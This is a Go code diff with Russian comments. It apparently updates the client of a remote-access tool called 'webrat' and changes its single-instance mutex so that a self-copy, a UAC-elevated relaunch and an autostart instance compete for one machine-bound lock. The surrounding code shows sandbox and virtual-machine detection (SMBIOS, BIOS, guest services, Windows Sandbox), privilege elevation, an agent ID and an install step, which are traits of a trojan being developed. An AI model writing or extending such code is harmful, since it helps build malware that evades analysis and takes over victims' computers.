@@ -94,8 +94,10 @@ var (
 	procCreateMutexW         = kernel32.NewProc("CreateMutexW")
 	procGetTickCount64       = kernel32.NewProc("GetTickCount64")
 	procGlobalMemoryStatusEx = kernel32.NewProc("GlobalMemoryStatusEx")
+	procCloseHandle          = kernel32.NewProc("CloseHandle")
 
 	mutexHandle uintptr
+	mutexName   string
 	idMu        sync.RWMutex
 	agentID     string
 	streamOn    atomic.Bool
@@ -430,13 +432,11 @@ func typeText(s string) {
 
 // ======================================================================
 //  АНТИ ВИРТУАЛ
-//
 //  strong (4) — SMBIOS, BIOS, модель железа, диск, гостевые службы и
-//  пакеты дополнений, процессы дополнений, windows sandbox.
+//  дополнения, процессы дополнений, windows sandbox.
 //  weak (1) — мало ядер, мало памяти, hypervisor-бит, MAC гостевого OUI.
-//  Вердикт: strong >= 2 ИЛИ (strong >= 1 И сумма >= 6). Одни weak порог
-//  не набирают — живой хост с Hyper-V, VBS или VMware Workstation не
-//  отсеивается. Причина всегда пишется в %TEMP%\webrat\vm.log.
+//  Вердикт: strong >= 2 ИЛИ (strong >= 1 И сумма >= 6). Причина — в
+//  %TEMP%\webrat\vm.log.
 // ======================================================================
 
 const (
@@ -732,16 +732,36 @@ func relaunchElevated() bool {
 	return true
 }
 
-// мьютекс оставляем как информацию, но второй экземпляр больше не выходит:
-// id детерминированный, сервер схлопывает дубли в одну запись,
-// поэтому клиент появляется всегда, сколько раз exe ни запусти
-func singleInstance() bool {
-	h, _ := os.Hostname()
-	name, _ := syscall.UTF16PtrFromString(`Local\webrat_` + h + "_" + os.Getenv("USERNAME"))
-	if m, _, _ := procCreateMutexW.Call(0, 0, uintptr(unsafe.Pointer(name))); m != 0 {
-		mutexHandle = m
+// мьютекс привязан к машине, а не к пути: копия себя, перезапуск через UAC
+// и автозапуск борются за одно имя, поэтому второй процесс выходит
+func instanceMutex() string {
+	if mutexName == "" {
+		mutexName = `Local\webrat_single_` + machineID()
 	}
-	return true
+	return mutexName
+}
+
+// acquireLock ждёт освобождения до wait: копия и UAC-перезапуск стартуют,
+// пока предыдущий процесс ещё жив, и без ожидания выходили бы сразу
+func acquireLock(wait time.Duration) bool {
+	name, _ := syscall.UTF16PtrFromString(instanceMutex())
+	deadline := time.Now().Add(wait)
+	for {
+		m, _, err := procCreateMutexW.Call(0, 0, uintptr(unsafe.Pointer(name)))
+		if m == 0 {
+			return true
+		}
+		if e, ok := err.(syscall.Errno); ok && e == 183 {
+			procCloseHandle.Call(m)
+			if time.Now().After(deadline) {
+				return false
+			}
+			time.Sleep(250 * time.Millisecond)
+			continue
+		}
+		mutexHandle = m
+		return true
+	}
 }
 
 // ---- пути ----
@@ -1865,7 +1885,10 @@ func main() {
 		time.Sleep(400 * time.Millisecond)
 		return
 	}
-	singleInstance()
+	if !acquireLock(6 * time.Second) {
+		time.Sleep(300 * time.Millisecond)
+		return
+	}
 
 	procSetProcessDPIAware.Call()
 	install()
